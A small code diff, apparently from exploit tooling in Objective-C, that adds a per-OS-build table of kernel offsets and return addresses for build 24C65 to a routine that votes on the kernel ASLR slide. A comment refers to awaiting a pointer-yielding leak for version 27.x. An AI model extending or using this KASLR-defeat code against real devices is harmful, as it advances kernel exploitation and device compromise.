@@ -343,6 +343,7 @@ static void p201_try_vote_and_lock(NSString *docs, NSMutableArray<NSNumber *> *a
     const uint32_t *offs = NULL, *ras = NULL;
     if ([osv isEqualToString:@"23F77"]) { offs = p201_offs_23F77; ras = p201_ras_23F77; }
     else if ([osv isEqualToString:@"23H30"]) { offs = p201_offs_23H30; ras = p201_ras_23H30; }
+    else if ([osv isEqualToString:@"24C65"]) { offs = p201_offs_24C65; ras = p201_ras_24C65; }   /* 27.x leak TBD; table ready for any pointer-yielding leak */
     else {
         static BOOL s_warnedNoTable = NO;
         if (!s_warnedNoTable) { s_warnedNoTable = YES; L([NSString stringWithFormat:@"[kslide] no embedded RA table for osversion %@ — sidecars saved for offline p201_slide_vote.py", osv]); }
